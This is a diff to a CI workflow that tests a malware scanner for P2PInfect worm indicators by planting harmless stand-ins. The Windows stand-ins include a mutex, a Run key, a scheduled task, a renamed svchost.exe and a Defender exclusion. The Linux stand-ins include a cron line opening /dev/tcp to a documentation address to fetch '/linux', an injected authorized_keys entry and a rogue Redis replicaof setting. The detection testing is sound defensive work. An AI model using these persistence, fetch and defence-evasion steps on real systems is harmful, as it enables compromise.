@@ -63,6 +63,15 @@ env:
     (it prints ok) was run here
     /bin/busybox UNSTABLE was run here
     SSH connections with the client fingerprint (HASSH) 01ca35584ad5a1b66cf6a9846b5b2821
+  # 1.5.4: P2PInfect's Windows build decompiled (20 December): what its Redis spreader leaves on Linux (a cron file and an
+  # authorized_keys file written by Redis, settings saved into redis.conf, a replicaof line) and /tmp/.opass holding a
+  # password other than 123456 (the worm writes the password that worked there).
+  NEW_CHECKS_154: |
+    /tmp/.opass exists and holds one short line (not shown)
+    Redis was made to write this cron file
+    Redis was made to write this key file
+    has a setting P2PInfect's Redis spreader sets
+    makes this Redis a replica of 192.0.2.7:8443
 jobs:
   windows:
     runs-on: windows-latest
@@ -96,6 +105,18 @@ jobs:
         Greenshift 12.8.3 is installed in
         CVE-2026-2589 (
         requests in the log carry marks of the NemesIIS kit
+      # 1.5.4: P2PInfect's Windows build decompiled (20 December): its mutex, start-up value, task, firewall rule names,
+      # monitor as svchost.exe in a temporary folder, peer store .cache.db, Defender exclusion and the miner's forced texts.
+      NEW_CHECKS_154_WIN: |
+        holds the mutex hello_botnet
+        has a value MicrosoftSync
+        A scheduled task is named "Microsoft Sync"
+        A firewall rule has the name redisb
+        is a program named svchost.exe outside System32
+        is an SQLite file with the tables nodes and vulns next to a program
+        Microsoft Defender does not scan
+        holds fuckxmruser and www.baidu.com:3333
+        has fuckxmruser in its command line
     steps:
       - uses: actions/checkout@v4
       - name: Lists
@@ -349,6 +370,37 @@ jobs:
             if ($miss.Count) { Write-Host "Missing in ${ps}: $($miss -join ' | ')"; $fail = 1 }
           }
           exit $fail
+      - name: 1.5.4 checks fire, Windows PowerShell 5.1 and PowerShell 7
+        shell: powershell
+        run: |
+          # Harmless stand-ins for P2PInfect's Windows build: a PowerShell process holding the mutex hello_botnet, a start-up
+          # value and a scheduled task named as the monitor makes them (the task runs cmd /c exit, never triggered), a block
+          # rule named redisb, a copy of PING.EXE named svchost.exe in the temporary folder (not started), a .cache.db with
+          # the worm's two table definitions next to another PING.EXE copy, a Defender exclusion for the temporary folder,
+          # a text file named .exe holding the miner's two forced texts, and PowerShell sleeping with one in its command line.
+          $p1 = Start-Process powershell -ArgumentList "-NoProfile", "-Command", "`$m = New-Object System.Threading.Mutex(`$false, 'hello_botnet'); Start-Sleep 300" -PassThru -WindowStyle Hidden
+          $p2 = Start-Process powershell -ArgumentList "-NoProfile", "-Command", "Start-Sleep 300 # -u fuckxmruser" -PassThru -WindowStyle Hidden
+          $run = "HKCU:\Software\Microsoft\Windows\CurrentVersion\Run"; if (-not (Test-Path $run)) { New-Item -Path $run -Force | Out-Null }
+          New-ItemProperty -Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\Run" -Name MicrosoftSync -Value "C:\Users\Public\stand-in.exe" -Force | Out-Null
+          Register-ScheduledTask -TaskName "Microsoft Sync" -Action (New-ScheduledTaskAction -Execute cmd.exe -Argument "/c exit 0") | Out-Null
+          New-NetFirewallRule -Name redisb -DisplayName "Microsoft Sync" -Direction Inbound -Action Block -Protocol TCP -LocalPort 6379 | Out-Null
+          Copy-Item (Join-Path $env:windir "System32\PING.EXE") (Join-Path $env:TEMP "svchost.exe")
+          $d = Join-Path $env:TEMP "p2pstandin"; New-Item -ItemType Directory -Force $d | Out-Null
+          Copy-Item (Join-Path $env:windir "System32\PING.EXE") (Join-Path $d "qwertyuiop.exe")
+          [IO.File]::WriteAllText((Join-Path $d ".cache.db"), "SQLite format 3`0 stand-in CREATE TABLE nodes(i varchar(30) primary key, p integer, k integer, d BLOB) CREATE TABLE vulns(i varchar(30), t integer, k integer, d BLOB)")
+          [IO.File]::WriteAllText((Join-Path $d "standin-miner.exe"), "stand-in text, not a program: fuckxmruser www.baidu.com:3333")
+          Add-MpPreference -ExclusionPath $env:TEMP
+          Start-Sleep 3
+          $fail = 0
+          foreach ($ps in @("powershell", "pwsh")) {
+            $out = & $ps -NoProfile -ExecutionPolicy Bypass -File scanners\acidripp-scan.ps1 -Offline off -NoReport
+            $out | Where-Object { $_ -match "P2PInfect|hello_botnet|MicrosoftSync|Microsoft Sync|svchost|cache\.db|Defender|fuckxmruser" }
+            $miss = @($env:NEW_CHECKS_154_WIN -split "`n" | Where-Object { $_ } | Where-Object { -not ($out -match [Regex]::Escape($_)) })
+            if ($miss.Count) { Write-Host "Missing in ${ps}: $($miss -join ' | ')"; $fail = 1 }
+          }
+          Stop-Process -Id $p1.Id, $p2.Id -Force -ErrorAction SilentlyContinue
+          Remove-MpPreference -ExclusionPath $env:TEMP
+          exit $fail
       - name: Online, the way a visitor runs it
         shell: powershell
         run: |
@@ -412,7 +464,7 @@ jobs:
       - name: Clean machine, no 1.4.0 finding
         run: |
           out="$(sudo sh scanners/acidripp-scan.sh --offline off --no-report)"
-          printf '%s\n%s\n%s\n%s\n%s\n%s\n%s\n%s\n%s\n' "$NEW_CHECKS" "$NEW_CHECKS_LINUX" "$NEW_CHECKS_142" "$NEW_CHECKS_150" "$NEW_CHECKS_150_LINUX" "$NEW_CHECKS_151" "$NEW_CHECKS_152" "$NEW_CHECKS_152_LINUX" "$NEW_CHECKS_153" | while IFS= read -r n; do
+          printf '%s\n%s\n%s\n%s\n%s\n%s\n%s\n%s\n%s\n%s\n' "$NEW_CHECKS" "$NEW_CHECKS_LINUX" "$NEW_CHECKS_142" "$NEW_CHECKS_150" "$NEW_CHECKS_150_LINUX" "$NEW_CHECKS_151" "$NEW_CHECKS_152" "$NEW_CHECKS_152_LINUX" "$NEW_CHECKS_153" "$NEW_CHECKS_154" | while IFS= read -r n; do
             [ -n "$n" ] || continue
             [ "$n" = "WARN  Process" ] && continue   # too general for a clean-machine check; the planted run needs it
             printf '%s' "$out" | grep -q -F -- "$n" && { echo "Found on a clean machine: $n"; exit 1; }
@@ -649,6 +701,25 @@ jobs:
           check "$out" sh
           if [ "$(uname)" = Linux ]; then
             # the same with busybox's sh, grep, awk, sed and sort (set up in the 1.4.2 busybox step)
+            out="$(sudo env PATH="$RUNNER_TEMP/bb:$PATH" busybox sh scanners/acidripp-scan.sh --offline off --no-report)"
+            check "$out" busybox
+          fi
+      - name: 1.5.4 checks fire
+        run: |
+          # Harmless stand-ins for what P2PInfect's Redis spreader leaves: a cron file and an authorized_keys file that start
+          # with a Redis dump header (text, documentation addresses, a made-up key), a redis.conf with settings it saves and a
+          # replicaof line, and /tmp/.opass holding a made-up password. Nothing runs.
+          K=/root/.ssh; [ "$(uname)" = Darwin ] && K=/var/root/.ssh
+          sudo mkdir -p /var/spool/cron /etc/redis "$K"
+          printf 'REDIS0011 stand-in\n*/1 * * * * root exec 6<>/dev/tcp/192.0.2.5/7000 && echo -n "GET /linux" >&6\n' | sudo tee /var/spool/cron/root >/dev/null
+          printf 'REDIS0011 stand-in\nssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIStandinStandinStandinStandinStandinStan standin\n' | sudo tee -a "$K/authorized_keys" >/dev/null
+          printf 'bind 127.0.0.1\nreplicaof 192.0.2.7 8443\nmasterauth windows\ndbfilename exp.so\n' | sudo tee /etc/redis/redis.conf >/dev/null
+          printf 'oldpw42\n' > /tmp/.opass
+          check() { printf '%s\n' "$NEW_CHECKS_154" | while IFS= read -r n; do [ -n "$n" ] || continue; printf '%s' "$1" | grep -q -F -- "$n" || { echo "Missing ($2): $n"; exit 1; }; done; }
+          out="$(sudo sh scanners/acidripp-scan.sh --offline off --no-report)"
+          printf '%s\n' "$out" | grep -E 'opass|REDIS|redis\.conf' || true
+          check "$out" sh
+          if [ "$(uname)" = Linux ]; then
             out="$(sudo env PATH="$RUNNER_TEMP/bb:$PATH" busybox sh scanners/acidripp-scan.sh --offline off --no-report)"
             check "$out" busybox
           fi
